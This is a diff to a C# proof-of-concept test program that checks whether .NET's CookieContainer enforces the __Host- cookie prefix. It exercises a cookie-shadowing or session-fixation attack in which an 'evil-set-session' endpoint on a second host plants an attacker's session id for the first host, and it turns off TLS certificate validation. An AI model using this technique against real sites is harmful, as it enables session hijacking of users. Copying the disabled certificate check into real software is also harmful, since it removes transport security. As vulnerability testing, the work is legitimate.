@@ -363,8 +363,8 @@ internal static class Program
 
         var j9 = new CookieContainer();
         j9.SetCookies(a, "__Host-sid=BAD_PATH; Domain=example.com; Path=/app; Secure");
-        bool j9Accepted = j9.GetCookies(a).Count == 1;
-        Check("ARM_HOST_BAD_PATH_ACCEPTED", j9Accepted, $"header_to_bapp=[{j9.GetCookieHeader(new Uri($"https://{HostB}/app/x"))}]");
+        string h9bApp = j9.GetCookieHeader(new Uri($"https://{HostB}/app/x"));
+        Check("ARM_HOST_BAD_PATH_ACCEPTED", h9bApp.Contains("__Host-sid=BAD_PATH", StringComparison.Ordinal), $"header_to_bapp=[{h9bApp}]");
 
         var j10 = new CookieContainer();
         j10.SetCookies(a, "__HOST-sid=UPPER; Domain=example.com; Path=/; Secure");
@@ -448,18 +448,22 @@ internal static class Program
                 Check("CTRL_SESSION_UNCHANGED", ctrlGet.Trim() == "session-get=CTRL-VICTIM", $"ctrl=[{ctrlGet.Trim()}]");
 
                 // Default config: HttpClientHandler with its internally created CookieContainer (no explicit jar).
-                using (var defaultHandler = new HttpClientHandler
+                var attackerDefaultJar = new CookieContainer();
+                using (HttpClient attackerDefaultClient = MakeClient(attackerDefaultJar))
                 {
-                    AllowAutoRedirect = false,
-                    UseProxy = false,
-                    ServerCertificateCustomValidationCallback = HttpClientHandler.DangerousAcceptAnyServerCertificateValidator,
-                })
-                using (var defaultClient = new HttpClient(defaultHandler))
-                {
+                    await attackerDefaultClient.GetStringAsync($"{BaseA}/session-init?value=ATTACKER-DEFAULT");
+                    string attackerDefaultSid = CookieValue(attackerDefaultJar, BaseA, "__Host-session");
+                    using var defaultHandler = new HttpClientHandler
+                    {
+                        AllowAutoRedirect = false,
+                        UseProxy = false,
+                        ServerCertificateCustomValidationCallback = HttpClientHandler.DangerousAcceptAnyServerCertificateValidator,
+                    };
+                    using var defaultClient = new HttpClient(defaultHandler);
                     await defaultClient.GetStringAsync($"{BaseA}/session-init?value=DEFAULT-HANDLER");
-                    await defaultClient.GetStringAsync($"{BaseB}/evil-set-session?value={Uri.EscapeDataString(attackerSid)}");
+                    await defaultClient.GetStringAsync($"{BaseB}/evil-set-session?value={Uri.EscapeDataString(attackerDefaultSid)}");
                     string dGet = await defaultClient.GetStringAsync($"{BaseA}/session-get");
-                    Check("E2E_DEFAULT_HANDLER_JAR_SHADOWED", dGet.Trim() == "session-get=ATTACKER-BASE", $"default-handler=[{dGet.Trim()}]");
+                    Check("E2E_DEFAULT_HANDLER_JAR_SHADOWED", dGet.Trim() == "session-get=ATTACKER-DEFAULT", $"default-handler=[{dGet.Trim()}]");
                 }
 
                 // Repair emulation: a client that enforces the prefix rule before handing Set-Cookie to CookieContainer.
